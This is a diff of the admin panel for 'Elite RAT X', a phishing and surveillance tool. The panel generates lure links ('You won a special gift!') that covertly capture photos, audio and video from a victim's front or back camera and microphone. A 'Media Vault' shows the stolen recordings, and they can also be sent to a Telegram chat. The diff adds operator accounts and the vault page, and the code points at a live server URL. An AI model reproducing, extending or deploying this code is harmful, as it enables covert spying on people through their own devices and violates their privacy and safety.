@@ -6,81 +6,130 @@
     <title>Elite RAT X - Admin Panel</title>
     <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
     <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; -webkit-tap-highlight-color: transparent; }
         body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); color: #4A2C2A; min-height: 100vh; padding: 20px 15px; padding-bottom: 80px; overflow-x: hidden; }
-        .header { text-align: center; margin-bottom: 25px; }
-        .header h1 { font-size: 28px; color: #FF6B6B; font-weight: 700; text-shadow: 1px 1px 2px rgba(0,0,0,0.1); }
-        .header p { font-size: 15px; color: #888; margin-top: 5px; }
-        .card { background: #ffffff; border-radius: 25px; padding: 25px; margin-bottom: 20px; box-shadow: 0 15px 30px rgba(255, 107, 107, 0.15); border: 3px solid #FFD166; position: relative; }
-        .card-title { font-size: 18px; font-weight: 700; color: #FF6B6B; margin-bottom: 15px; display: flex; align-items: center; gap: 8px; }
-        .input-group { margin-bottom: 15px; }
+
+        #authScreen { position: fixed; inset: 0; z-index: 10000; background: linear-gradient(135deg, #1a1a1a 0%, #2a1a1a 100%); display: flex; align-items: center; justify-content: center; padding: 20px; overflow-y: auto; }
+        .auth-box { background: #fff; border: 4px solid #FFD166; border-radius: 30px; padding: 30px 22px; width: 100%; max-width: 380px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
+        .auth-box h1 { font-size: 24px; color: #FF6B6B; margin-bottom: 6px; font-weight: 700; }
+        .auth-box p { font-size: 13px; color: #888; margin-bottom: 20px; }
+
+        .auth-tabs { display: flex; background: #FFF5E4; border-radius: 14px; padding: 5px; margin-bottom: 16px; border: 2px solid #FFD166; }
+        .auth-tab { flex: 1; padding: 12px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; text-align: center; user-select: none; transition: 0.2s; }
+        .auth-tab:hover { color: #FF6B6B; }
+        .auth-tab.active { background: #FF6B6B; color: #fff; }
+
+        .auth-box input { width: 100%; padding: 14px 18px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 16px; font-size: 15px; font-weight: 600; margin-bottom: 12px; outline: none; text-align: center; color: #4A2C2A; }
+        .auth-box input:focus { border-color: #FF6B6B; box-shadow: 0 0 15px rgba(255,107,107,0.3); }
+        .auth-btn { width: 100%; padding: 15px; background: #FF6B6B; color: #fff; border: none; border-radius: 16px; font-size: 17px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; }
+        .auth-btn:active { transform: translateY(6px); box-shadow: 0 0 0 #E85555; }
+        .auth-err { color: #FF6B6B; font-size: 13px; font-weight: 600; margin-top: 10px; min-height: 18px; }
+
+        #mainApp { display: none; }
+        .header { text-align: center; margin-bottom: 20px; }
+        .header h1 { font-size: 25px; color: #FF6B6B; font-weight: 700; }
+        .header p { font-size: 13px; color: #888; margin-top: 4px; }
+        .topbar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; max-width: 500px; margin-left: auto; margin-right: auto; }
+        .menu-btn { background: #FF6B6B; color: #fff; border: none; padding: 10px 16px; border-radius: 12px; font-size: 14px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 0 #E85555; }
+        .menu-btn:active { transform: translateY(4px); box-shadow: 0 0 0 #E85555; }
+        .logout-btn { background: #fff; color: #FF6B6B; border: 2px solid #FF6B6B; padding: 8px 14px; border-radius: 12px; font-size: 13px; font-weight: 700; cursor: pointer; }
+
+        .drawer-overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.5); z-index: 9000; }
+        .drawer-overlay.open { display: block; }
+        .drawer { position: fixed; top: 0; left: -300px; width: 280px; height: 100%; background: #1a1a1a; z-index: 9001; transition: left 0.3s ease; padding: 25px 18px; overflow-y: auto; }
+        .drawer.open { left: 0; }
+        .drawer h2 { color: #FF6B6B; font-size: 19px; margin-bottom: 18px; font-weight: 700; }
+        .drawer-item { display: flex; align-items: center; gap: 12px; padding: 14px 16px; border-radius: 14px; margin-bottom: 8px; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer; background: rgba(255,255,255,0.05); border: 1px solid rgba(255,255,255,0.08); }
+        .drawer-item:hover { background: rgba(255,107,107,0.2); border-color: #FF6B6B; }
+        .drawer-item .icon { font-size: 20px; }
+        .drawer-footer { margin-top: 30px; padding-top: 18px; border-top: 1px solid rgba(255,255,255,0.1); color: #666; font-size: 12px; text-align: center; }
+
+        .card { background: #fff; border-radius: 25px; padding: 22px; margin-bottom: 18px; box-shadow: 0 15px 30px rgba(255, 107, 107, 0.15); border: 3px solid #FFD166; max-width: 500px; margin-left: auto; margin-right: auto; }
+        .card-title { font-size: 17px; font-weight: 700; color: #FF6B6B; margin-bottom: 14px; }
+        .input-group { margin-bottom: 14px; }
         label { display: block; font-size: 13px; color: #888; margin-bottom: 6px; font-weight: 600; }
-        select, input[type="text"] { width: 100%; padding: 14px 16px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 15px; color: #4A2C2A; font-size: 15px; font-weight: 500; outline: none; transition: 0.3s; }
-        select:focus, input:focus { border-color: #FF6B6B; box-shadow: 0 0 10px rgba(255, 107, 107, 0.2); }
-        .btn { width: 100%; padding: 16px; background: #FF6B6B; color: white; border: none; border-radius: 15px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; transition: 0.1s; margin-top: 10px; }
-        .btn:active { transform: translateY(6px); box-shadow: 0 0px 0 #E85555; }
-        .active-link-item { background: #FFF5E4; border: 2px dashed #FFD166; padding: 12px; border-radius: 12px; margin-top: 12px; }
-        .active-link-item p { font-size: 12px; color: #FF6B6B; word-break: break-all; margin-bottom: 8px; font-weight: 600; }
+        select, input[type="text"] { width: 100%; padding: 14px 16px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 15px; color: #4A2C2A; font-size: 15px; font-weight: 500; outline: none; }
+        select:focus, input:focus { border-color: #FF6B6B; box-shadow: 0 0 10px rgba(255,107,107,0.2); }
+        .btn { width: 100%; padding: 15px; background: #FF6B6B; color: #fff; border: none; border-radius: 15px; font-size: 17px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; margin-top: 8px; }
+        .btn:active { transform: translateY(6px); box-shadow: 0 0 0 #E85555; }
+        .active-link-item { background: #FFF5E4; border: 2px dashed #FFD166; padding: 12px; border-radius: 12px; margin-top: 10px; }
+        .active-link-item p { font-size: 12px; color: #FF6B6B; word-break: break-all; margin-bottom: 6px; font-weight: 600; }
         .copy-sm-btn { background: #FFD166; color: #4A2C2A; border: none; padding: 6px 12px; border-radius: 8px; font-size: 12px; font-weight: 700; cursor: pointer; }
-        .tabs { display: flex; background: #FFF5E4; border-radius: 15px; padding: 6px; margin-bottom: 15px; border: 2px solid #FFD166; }
-        .tab { flex: 1; text-align: center; padding: 10px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; transition: 0.3s; }
-        .tab.active { background: #FF6B6B; color: white; }
-        .gallery { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; }
-        .gallery-item { background: #f0f0f0; border-radius: 15px; overflow: hidden; height: 140px; display: flex; align-items: center; justify-content: center; border: 2px solid #FFD166; position: relative; }
-        .gallery-item img, .gallery-item video { width: 100%; height: 100%; object-fit: cover; }
-        .audio-item { grid-column: span 2; padding: 15px; display: flex; flex-direction: column; gap: 10px; height: auto; background: #FFF5E4; }
-        .empty-text { grid-column: span 2; text-align: center; color: #aaa; font-size: 14px; padding: 20px 0; font-weight: 500; }
-        .save-btn { position: absolute; bottom: 8px; right: 8px; background: rgba(255,255,255,0.9); color: #FF6B6B; padding: 4px 8px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none; }
-        .modal-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); z-index: 9999; backdrop-filter: blur(4px); align-items: center; justify-content: center; padding: 20px; }
-        .modal-box { background: #ffffff; border: 4px solid #FFD166; border-radius: 30px; padding: 30px 20px; text-align: center; width: 100%; max-width: 350px; box-shadow: 0 20px 40px rgba(0,0,0,0.3); animation: popIn 0.3s ease-out; }
-        @keyframes popIn { 0% { transform: scale(0.8); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-        .modal-box h2 { font-size: 24px; color: #FF6B6B; margin-bottom: 10px; font-weight: 700; }
-        .modal-box p { font-size: 15px; color: #666; margin-bottom: 20px; line-height: 1.5; }
-        .tg-btn { display: block; width: 100%; padding: 16px; background: #FF6B6B; color: white; font-weight: 700; font-size: 16px; border-radius: 15px; text-decoration: none; margin-bottom: 15px; box-shadow: 0 6px 0 #E85555; transition: 0.1s; }
-        .tg-btn:active { transform: translateY(6px); box-shadow: 0 0px 0 #E85555; }
-        .close-btn { background: none; border: none; color: #888; font-size: 14px; font-weight: 600; cursor: pointer; text-decoration: underline; }
+
+        #vaultPage { display: none; position: fixed; inset: 0; z-index: 8000; background: #0d0d0d; color: #fff; padding: 20px 15px; overflow-y: auto; }
+        #vaultPage.open { display: block; }
+        .vault-header { display: flex; align-items: center; gap: 12px; margin-bottom: 18px; max-width: 900px; margin-left: auto; margin-right: auto; }
+        .back-btn { background: #FF6B6B; color: #fff; border: none; padding: 10px 16px; border-radius: 12px; font-size: 14px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 0 #E85555; }
+        .vault-title { font-size: 19px; font-weight: 700; color: #FF6B6B; }
+        .vault-timer { margin-left: auto; font-size: 12px; color: #888; font-weight: 600; }
+        .vault-tabs { display: flex; background: #1a1a1a; border-radius: 15px; padding: 6px; margin-bottom: 18px; border: 2px solid #333; max-width: 900px; margin-left: auto; margin-right: auto; }
+        .vault-tab { flex: 1; text-align: center; padding: 11px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; }
+        .vault-tab.active { background: #FF6B6B; color: #fff; }
+        .vault-gallery { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; max-width: 900px; margin-left: auto; margin-right: auto; }
+        @media (min-width: 700px) { .vault-gallery { grid-template-columns: repeat(3, 1fr); } }
+        .vault-item { background: #1a1a1a; border-radius: 15px; overflow: hidden; height: 150px; display: flex; align-items: center; justify-content: center; border: 1px solid #333; position: relative; }
+        .vault-item img, .vault-item video { width: 100%; height: 100%; object-fit: cover; }
+        .vault-audio-item { grid-column: 1 / -1; padding: 15px; display: flex; flex-direction: column; gap: 10px; height: auto; }
+        .vault-empty { grid-column: 1 / -1; text-align: center; color: #555; font-size: 14px; padding: 30px 0; font-weight: 500; }
+        .vault-save { position: absolute; bottom: 8px; right: 8px; background: rgba(255,107,107,0.9); color: #fff; padding: 5px 10px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none; }
     </style>
 </head>
 <body>
 
-    <div class="header">
-        <h1>👑 Welcome to Elite RAT X</h1>
-        <p>Your Premium Control Center</p>
+    <div id="authScreen">
+        <div class="auth-box">
+            <h1>👑 Elite Panel</h1>
+            <p>Creator account</p>
+            <div class="auth-tabs">
+                <div class="auth-tab active" id="tabLogin" onclick="switchAuth('login')">Login</div>
+                <div class="auth-tab" id="tabRegister" onclick="switchAuth('register')">Register</div>
+            </div>
+            <input type="text" id="usernameInput" placeholder="Username" autocomplete="off">
+            <input type="password" id="passwordInput" placeholder="Password" autocomplete="off">
+            <button class="auth-btn" id="authBtn" onclick="doAuth()">🔓 Login</button>
+            <div class="auth-err" id="authErr"></div>
+        </div>
     </div>
 
-    <div class="container" style="max-width: 500px; margin: 0 auto;">
+    <div id="mainApp">
+        <div class="topbar">
+            <button class="menu-btn" onclick="openDrawer()">☰ Menu</button>
+            <button class="logout-btn" onclick="doLogout()">Logout</button>
+        </div>
+        <div class="header">
+            <h1>👑 Elite RAT X</h1>
+            <p id="welcomeLine">Welcome</p>
+        </div>
+
         <div class="card">
             <div class="card-title">🔗 Generate Target Link</div>
             <div class="input-group">
                 <label>Capture Mode</label>
                 <select id="action">
                     <option value="photo">📸 Photos (20 Snaps)</option>
-                    <option value="audio">🎙️ Audio (Continuous)</option>
-                    <option value="video">🎥 Video (Continuous)</option>
-                    <option value="both">🔥 Both (Photo + Video)</option>
+                    <option value="audio">🎙️ Audio (5s chunks)</option>
+                    <option value="video">🎥 Video (5s chunks)</option>
+                    <option value="both">🔥 Both</option>
                 </select>
             </div>
             <div class="input-group">
                 <label>Camera</label>
                 <select id="cam">
-                    <option value="front">🤳 Front Camera</option>
-                    <option value="back">📸 Back Camera</option>
-                    <option value="none">No Camera (Audio only)</option>
+                    <option value="front">🤳 Front</option>
+                    <option value="back">📸 Back</option>
+                    <option value="none">No Camera</option>
                 </select>
             </div>
             <div class="input-group">
                 <label>Custom Message</label>
-                <input type="text" id="msg" placeholder="Message for target..." value="You won a special gift! 🎁">
+                <input type="text" id="msg" value="You won a special gift! 🎁">
             </div>
             <div class="input-group">
-                <label>Send To Chat ID (optional)</label>
+                <label>Chat ID (optional — Telegram delivery)</label>
                 <input type="text" id="chatIdInput" placeholder="e.g. 123456789">
             </div>
-
             <button class="btn" onclick="generateLink()">⚡ Generate Link</button>
-
-            <div id="resultBox" style="display:none; margin-top: 15px;">
-                <p style="font-size:13px; color:#888; font-weight:600; margin-bottom:5px;">Your Short Link:</p>
+            <div id="resultBox" style="display:none; margin-top: 12px;">
                 <div class="active-link-item">
                     <p id="linkText"></p>
                     <button class="copy-sm-btn" onclick="copyCurrentLink()">📋 Copy Link</button>
@@ -89,67 +138,187 @@
         </div>
 
         <div class="card" id="activeLinksCard" style="display:none;">
-            <div class="card-title">⏳ Active Links (Auto Delete in 30m)</div>
+            <div class="card-title">⏳ Active Links (30 min expiry)</div>
             <div id="activeLinksList"></div>
-        </div>
-
-        <div class="card">
-            <div class="card-title">📂 Media Vault</div>
-            <div class="tabs">
-                <div class="tab active" onclick="switchTab('photo', event)">Photos</div>
-                <div class="tab" onclick="switchTab('audio', event)">Audio</div>
-                <div class="tab" onclick="switchTab('video', event)">Videos</div>
-            </div>
-            <div class="gallery" id="gallery">
-                <div class="empty-text">Waiting for live captures...</div>
-            </div>
         </div>
     </div>
 
-    <div class="modal-overlay" id="tgModal">
-        <div class="modal-box">
-            <h2>⚠️ Important Notice</h2>
-            <p>Join our official Telegram channel for premium updates, VIP tools, and to keep your access active.</p>
-            <a href="https://t.me/elitevishal" target="_blank" class="tg-btn" onclick="closeTgPopup()">Join @EliteVishal</a>
-            <button class="close-btn" onclick="closeTgPopup()">Close & Continue</button>
+    <div class="drawer-overlay" id="drawerOverlay" onclick="closeDrawer()"></div>
+    <div class="drawer" id="drawer">
+        <h2>👑 Elite Panel</h2>
+        <div class="drawer-item" onclick="goHome()"><span class="icon">🏠</span> Home</div>
+        <div class="drawer-item" onclick="openVault()"><span class="icon">📂</span> Media Vault</div>
+        <div class="drawer-footer">Elite RAT X v2.1</div>
+    </div>
+
+    <div id="vaultPage">
+        <div class="vault-header">
+            <button class="back-btn" onclick="closeVault()">← Back</button>
+            <div class="vault-title">📂 Media Vault</div>
+            <div class="vault-timer" id="vaultTimer">30m auto-delete</div>
+        </div>
+        <div class="vault-tabs">
+            <div class="vault-tab active" onclick="switchVaultTab('photo', event)">Photos</div>
+            <div class="vault-tab" onclick="switchVaultTab('audio', event)">Audio</div>
+            <div class="vault-tab" onclick="switchVaultTab('video', event)">Videos</div>
+        </div>
+        <div class="vault-gallery" id="vaultGallery">
+            <div class="vault-empty">Loading...</div>
         </div>
     </div>
 
     <script>
-        // ---------- CONFIG ----------
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
         const WEBSITE_URL = "https://tech-daily-z7kg.onrender.com";
 
-        // ---------- ADMIN ID (URL se override, warna localStorage) ----------
-        const urlParams = new URLSearchParams(window.location.search);
-        const urlAdminId = urlParams.get('admin_id');
+        let authToken = localStorage.getItem("elite_token");
+        let myAdminId = localStorage.getItem("elite_admin_id");
+        let myUsername = localStorage.getItem("elite_username");
+        let authMode = 'login';
 
-        let adminId;
-        if (urlAdminId) {
-            adminId = urlAdminId;
-            localStorage.setItem("elite_admin_id", adminId);
-        } else {
-            adminId = localStorage.getItem("elite_admin_id");
-            if (!adminId) {
-                adminId = "user_" + Math.random().toString(36).substring(2, 10) + Date.now().toString().slice(-4);
-                localStorage.setItem("elite_admin_id", adminId);
+        function authHeaders() { return { "X-Auth-Token": authToken || "" }; }
+
+        function switchAuth(mode) {
+            authMode = mode;
+            document.getElementById('tabLogin').classList.toggle('active', mode === 'login');
+            document.getElementById('tabRegister').classList.toggle('active', mode === 'register');
+            document.getElementById('authBtn').innerText = mode === 'login' ? '🔓 Login' : '✨ Create Account';
+            document.getElementById('authErr').innerText = '';
+        }
+
+        async function doAuth() {
+            const uname = document.getElementById('usernameInput').value.trim().toLowerCase();
+            const pwd = document.getElementById('passwordInput').value;
+            const err = document.getElementById('authErr');
+            err.innerText = "";
+            if (!uname || !pwd) { err.innerText = "Fill both fields"; return; }
+            const endpoint = authMode === 'login' ? '/api/login' : '/api/register';
+            try {
+                const res = await fetch(`${SERVER_URL}${endpoint}`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: uname, password: pwd })
+                });
+                const data = await res.json();
+                if (res.ok && data.status === 'ok') {
+                    authToken = data.token;
+                    myAdminId = data.admin_id;
+                    myUsername = data.username;
+                    localStorage.setItem("elite_token", authToken);
+                    localStorage.setItem("elite_admin_id", myAdminId);
+                    localStorage.setItem("elite_username", myUsername);
+                    showApp();
+                } else {
+                    err.innerText = data.message || "Failed";
+                }
+            } catch (e) {
+                err.innerText = "Server error — try again";
             }
         }
 
-        let currentTab = 'photo';
-        let generatedLink = "";
+        function doLogout() {
+            localStorage.removeItem("elite_token");
+            localStorage.removeItem("elite_admin_id");
+            localStorage.removeItem("elite_username");
+            authToken = null; myAdminId = null; myUsername = null;
+            document.getElementById('mainApp').style.display = 'none';
+            document.getElementById('authScreen').style.display = 'flex';
+        }
 
-        // ---------- LINK GENERATION ----------
+        function showApp() {
+            document.getElementById('authScreen').style.display = 'none';
+            document.getElementById('mainApp').style.display = 'block';
+            document.getElementById('welcomeLine').innerText = `@${myUsername} • ID: ${myAdminId}`;
+            renderActiveLinks();
+        }
+
+        function openDrawer() { document.getElementById('drawer').classList.add('open'); document.getElementById('drawerOverlay').classList.add('open'); }
+        function closeDrawer() { document.getElementById('drawer').classList.remove('open'); document.getElementById('drawerOverlay').classList.remove('open'); }
+        function goHome() { closeDrawer(); closeVault(); }
+
+        let vaultTab = 'photo';
+        let vaultTimerInterval = null;
+        function openVault() {
+            closeDrawer();
+            document.getElementById('vaultPage').classList.add('open');
+            loadVaultMedia();
+            startVaultTimer();
+        }
+        function closeVault() {
+            document.getElementById('vaultPage').classList.remove('open');
+            if (vaultTimerInterval) { clearInterval(vaultTimerInterval); vaultTimerInterval = null; }
+        }
+        function startVaultTimer() {
+            if (vaultTimerInterval) clearInterval(vaultTimerInterval);
+            let secs = 30 * 60;
+            const el = document.getElementById('vaultTimer');
+            vaultTimerInterval = setInterval(() => {
+                secs--;
+                if (secs <= 0) {
+                    el.innerText = "Auto-delete now";
+                    clearInterval(vaultTimerInterval);
+                    return;
+                }
+                const m = Math.floor(secs / 60);
+                const s = secs % 60;
+                el.innerText = `Auto-delete in ${m}m ${s}s`;
+            }, 1000);
+            el.innerText = "Auto-delete in 30m";
+        }
+
+        function switchVaultTab(type, e) {
+            document.querySelectorAll('.vault-tab').forEach(t => t.classList.remove('active'));
+            if (e && e.target) e.target.classList.add('active');
+            vaultTab = type;
+            loadVaultMedia();
+        }
+
+        async function loadVaultMedia() {
+            const gallery = document.getElementById('vaultGallery');
+            if (!myAdminId) { gallery.innerHTML = '<div class="vault-empty">Not logged in</div>'; return; }
+            gallery.innerHTML = '<div class="vault-empty">Loading...</div>';
+            try {
+                const res = await fetch(`${SERVER_URL}/get_media/${encodeURIComponent(myAdminId)}/${vaultTab}`, { headers: authHeaders() });
+                if (res.status === 401) { doLogout(); return; }
+                const data = await res.json();
+                if (!Array.isArray(data) || data.length === 0) {
+                    gallery.innerHTML = `<div class="vault-empty">No ${vaultTab}s yet.</div>`;
+                    return;
+                }
+                gallery.innerHTML = '';
+                data.forEach(filename => {
+                    const url = `${SERVER_URL}/media/${encodeURIComponent(myAdminId)}/${vaultTab}/${encodeURIComponent(filename)}?token=${encodeURIComponent(authToken)}`;
+                    if (vaultTab === 'photo') {
+                        const div = document.createElement('div');
+                        div.className = 'vault-item';
+                        div.innerHTML = `<img src="${url}" onclick="window.open('${url}','_blank')"><a href="${url}" download class="vault-save">⬇ Save</a>`;
+                        gallery.appendChild(div);
+                    } else if (vaultTab === 'video') {
+                        const div = document.createElement('div');
+                        div.className = 'vault-item';
+                        div.innerHTML = `<video src="${url}" controls></video><a href="${url}" download class="vault-save">⬇ Save</a>`;
+                        gallery.appendChild(div);
+                    } else {
+                        const div = document.createElement('div');
+                        div.className = 'vault-item vault-audio-item';
+                        div.innerHTML = `<audio src="${url}" controls style="width:100%;"></audio><a href="${url}" download style="color:#FF6B6B; font-size:13px; text-align:center; font-weight:700;">⬇ Download Audio</a>`;
+                        gallery.appendChild(div);
+                    }
+                });
+            } catch (e) { gallery.innerHTML = '<div class="vault-empty">Error</div>'; }
+        }
+
+        let generatedLink = "";
         async function generateLink() {
             const act = document.getElementById('action').value;
             const cam = document.getElementById('cam').value;
             const msg = encodeURIComponent(document.getElementById('msg').value);
             const extraChat = document.getElementById('chatIdInput').value.trim();
 
-            let longLink = `${WEBSITE_URL}/?admin_id=${encodeURIComponent(adminId)}&cam=${cam}&act=${act}&msg=${msg}&cache=999`;
+            let longLink = `${WEBSITE_URL}/?admin_id=${encodeURIComponent(myAdminId)}&cam=${cam}&act=${act}&msg=${msg}&cache=999`;
             if (extraChat) longLink += `&chat_id=${encodeURIComponent(extraChat)}`;
 
-            document.getElementById('linkText').innerText = "Generating short link...";
+            document.getElementById('linkText').innerText = "Generating...";
             document.getElementById('resultBox').style.display = 'block';
 
             try {
@@ -157,132 +326,49 @@
                 if (res.ok) {
                     const txt = await res.text();
                     generatedLink = txt.startsWith("http") ? txt : longLink;
-                } else {
-                    generatedLink = longLink;
-                }
-            } catch (e) {
-                generatedLink = longLink;
-            }
+                } else { generatedLink = longLink; }
+            } catch (e) { generatedLink = longLink; }
 
             document.getElementById('linkText').innerText = generatedLink;
             saveActiveLink(generatedLink, act, cam);
         }
 
-        function copyCurrentLink() {
-            navigator.clipboard.writeText(generatedLink).then(() => {
-                alert("✅ Link Copied!");
-            });
-        }
+        function copyCurrentLink() { navigator.clipboard.writeText(generatedLink).then(() => alert("✅ Copied!")); }
 
-        // ---------- ACTIVE LINKS ----------
         function saveActiveLink(link, act, cam) {
             let links = JSON.parse(localStorage.getItem("elite_active_links") || "[]");
-            links.push({
-                url: link,
-                type: act.toUpperCase() + " | " + cam.toUpperCase(),
-                timestamp: Date.now()
-            });
+            links.push({ url: link, type: act.toUpperCase() + " | " + cam.toUpperCase(), timestamp: Date.now() });
             localStorage.setItem("elite_active_links", JSON.stringify(links));
             renderActiveLinks();
         }
-
         function renderActiveLinks() {
             let links = JSON.parse(localStorage.getItem("elite_active_links") || "[]");
-            const now = Date.now();
-            const thirtyMins = 30 * 60 * 1000;
-
-            links = links.filter(l => (now - l.timestamp) < thirtyMins);
+            links = links.filter(l => (Date.now() - l.timestamp) < 30 * 60 * 1000);
             localStorage.setItem("elite_active_links", JSON.stringify(links));
-
             const card = document.getElementById('activeLinksCard');
             const list = document.getElementById('activeLinksList');
-
-            if (links.length === 0) {
-                card.style.display = 'none';
-                return;
-            }
-
+            if (links.length === 0) { card.style.display = 'none'; return; }
             card.style.display = 'block';
             list.innerHTML = '';
             links.slice().reverse().forEach(l => {
                 const div = document.createElement('div');
                 div.className = 'active-link-item';
-                div.innerHTML = `
-                    <span style="font-size:11px; color:#FF6B6B; font-weight:700;">${l.type}</span>
-                    <p>${l.url}</p>
-                    <button class="copy-sm-btn" data-url="${l.url}">📋 Copy</button>
-                `;
+                div.innerHTML = `<span style="font-size:11px; color:#FF6B6B; font-weight:700;">${l.type}</span><p>${l.url}</p><button class="copy-sm-btn" data-url="${l.url}">📋 Copy</button>`;
                 list.appendChild(div);
             });
-
             list.querySelectorAll('.copy-sm-btn').forEach(btn => {
-                btn.addEventListener('click', () => {
-                    navigator.clipboard.writeText(btn.getAttribute('data-url'));
-                    alert('Copied!');
-                });
+                btn.addEventListener('click', () => { navigator.clipboard.writeText(btn.getAttribute('data-url')); alert('Copied!'); });
             });
         }
 
-        // ---------- GALLERY ----------
-        function switchTab(type, e) {
-            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-            if (e && e.target) e.target.classList.add('active');
-            currentTab = type;
-            fetchMedia();
+        if (authToken && myAdminId) {
+            fetch(`${SERVER_URL}/api/me`, { headers: authHeaders() })
+                .then(r => r.ok ? r.json() : Promise.reject())
+                .then(d => { myAdminId = d.admin_id; myUsername = d.username; showApp(); })
+                .catch(() => { doLogout(); });
+        } else {
+            document.getElementById('authScreen').style.display = 'flex';
         }
-
-        async function fetchMedia() {
-            try {
-                const res = await fetch(`${SERVER_URL}/get_media/${encodeURIComponent(adminId)}/${currentTab}`);
-                const data = await res.json();
-                const gallery = document.getElementById('gallery');
-
-                if (!Array.isArray(data) || data.length === 0) {
-                    gallery.innerHTML = `<div class="empty-text">No ${currentTab}s captured yet.</div>`;
-                    return;
-                }
-
-                gallery.innerHTML = '';
-                data.forEach(filename => {
-                    const url = `${SERVER_URL}/media/${encodeURIComponent(adminId)}/${currentTab}/${encodeURIComponent(filename)}`;
-
-                    if (currentTab === 'photo') {
-                        const div = document.createElement('div');
-                        div.className = 'gallery-item';
-                        div.innerHTML = `<img src="${url}" onclick="window.open('${url}', '_blank')"><a href="${url}" download class="save-btn">⬇ Save</a>`;
-                        gallery.appendChild(div);
-                    } else if (currentTab === 'video') {
-                        const div = document.createElement('div');
-                        div.className = 'gallery-item';
-                        div.innerHTML = `<video src="${url}" controls></video><a href="${url}" download class="save-btn">⬇ Save</a>`;
-                        gallery.appendChild(div);
-                    } else if (currentTab === 'audio') {
-                        const div = document.createElement('div');
-                        div.className = 'gallery-item audio-item';
-                        div.innerHTML = `<audio src="${url}" controls style="width: 100%;"></audio><a href="${url}" download style="color: #FF6B6B; font-size: 13px; text-align: center; font-weight:700;">⬇ Download Audio</a>`;
-                        gallery.appendChild(div);
-                    }
-                });
-            } catch (e) { console.log("Error fetching media", e); }
-        }
-
-        // ---------- TELEGRAM POPUP ----------
-        const tgModal = document.getElementById('tgModal');
-        function showTgPopup() { tgModal.style.display = 'flex'; }
-        function closeTgPopup() { tgModal.style.display = 'none'; }
-
-        window.onload = function() {
-            setTimeout(showTgPopup, 5000);
-            setInterval(() => {
-                if (tgModal.style.display !== 'flex') showTgPopup();
-            }, 15000);
-        };
-
-        // ---------- INIT ----------
-        fetchMedia();
-        renderActiveLinks();
-        setInterval(fetchMedia, 3000);
-        setInterval(renderActiveLinks, 60000);
     </script>
 </body>
 </html>
